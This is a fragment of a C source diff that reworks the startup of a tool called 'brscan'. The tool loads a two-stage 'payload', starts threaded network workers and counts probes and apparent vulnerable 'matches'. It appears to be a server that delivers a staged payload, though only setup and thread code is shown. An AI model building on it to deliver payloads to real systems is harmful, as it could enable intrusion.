-    seentab = calloc(1 << 16, sizeof *seentab);
-    seenmask = (1 << 16) - 1;
-
-    logf_("brscan :%d, workers %d, payload %lld bytes, stage1 %lld\n",
-          port, nworkers, (long long)payload_len, (long long)stage1_len);
-    for (int i = 0; i < nworkers; i++) {
-        pthread_t th;
-        struct worker_arg *wa = malloc(sizeof *wa);
-        wa->port = port;
-        wa->id = i;
-        if (pthread_create(&th, NULL, serve_loop, wa)) {
-            perror("pthread_create");
+    if (!strcmp(path, "-")) {
+        logf_("building the stream in memory (memfd)...\n");
+        payload_fd = create_sealed_payload_memfd();
+        if (payload_fd < 0) {
+            perror("create_sealed_payload_memfd");
             return 1;
         }
-        pthread_detach(th);
+    } else {
+        payload_fd = open(path, O_RDONLY | O_CLOEXEC);
+        if (payload_fd < 0) {
+            perror(path);
+            return 1;
+        }
+        struct stat st;
+        if (fstat(payload_fd, &st) < 0 || !S_ISREG(st.st_mode)) {
+            fprintf(stderr, "not a regular file: %s\n", path);
+            close(payload_fd);
+            return 1;
+        }
+        payload_len = st.st_size;
+        if (payload_len <= (off_t)sizeof STAGE2 + 3) {
+            fprintf(stderr, "payload file too short\n");
+            close(payload_fd);
+            return 1;
+        }
+        if (posix_fadvise(payload_fd, 0, payload_len, POSIX_FADV_WILLNEED) != 0)
+            logf_("warning: posix_fadvise failed\n");
+        stage1_len = payload_len - (off_t)sizeof STAGE2 - 3;
     }
-    for (;;) pause();
+
+    stage2_len = payload_len - stage1_len;
+    if (stage2_len <= 0 || (size_t)stage2_len > sizeof stage2_buf ||
+        pread(payload_fd, stage2_buf, (size_t)stage2_len, stage1_len) != stage2_len) {
+        fprintf(stderr, "cannot load stage2\n");
+        close(payload_fd);
+        return 1;
+    }
+
+    raise_nofile_limit((rlim_t)nworkers * MAXCONN + 1024);
+
+    struct sigaction sa_ign = { .sa_handler = SIG_IGN };
+    sigaction(SIGPIPE, &sa_ign, NULL);
+
+    struct sigaction sa_stop;
+    memset(&sa_stop, 0, sizeof sa_stop);
+    sa_stop.sa_handler = on_stop_signal;
+    sigaction(SIGINT, &sa_stop, NULL);
+    sigaction(SIGTERM, &sa_stop, NULL);
+
+    seentab = calloc(1 << 16, sizeof *seentab);
+    if (!seentab) {
+        perror("calloc seentab");
+        close(payload_fd);
+        return 1;
+    }
+    seenmask = (1 << 16) - 1;
+
+    pthread_t *threads = calloc((size_t)nworkers, sizeof *threads);
+    if (!threads) {
+        perror("calloc threads");
+        free(seentab);
+        close(payload_fd);
+        return 1;
+    }
+
+    logf_("brscan :%d, workers %d, payload %lld bytes\n",
+          port, nworkers, (long long)payload_len);
+
+    int started = 0;
+    for (int i = 0; i < nworkers; i++) {
+        struct worker_arg *wa = malloc(sizeof *wa);
+        if (!wa) break;
+        wa->port = port;
+        wa->id = i;
+        if (pthread_create(&threads[i], NULL, serve_loop, wa) != 0) {
+            perror("pthread_create");
+            free(wa);
+            break;
+        }
+        started++;
+    }
+
+    if (started == 0) {
+        free(threads);
+        free(seentab);
+        close(payload_fd);
+        return 1;
+    }
+
+    for (int i = 0; i < started; i++)
+        pthread_join(threads[i], NULL);
+
+    logf_("stopped: probes=%lu match=%lu other=%lu\n",
+          __atomic_load_n(&nprobes, __ATOMIC_RELAXED),
+          __atomic_load_n(&nvuln, __ATOMIC_RELAXED),
+          __atomic_load_n(&nother, __ATOMIC_RELAXED));
+
+    free(threads);
+    free(seentab);
+    close(payload_fd);
+    return 0;
 }
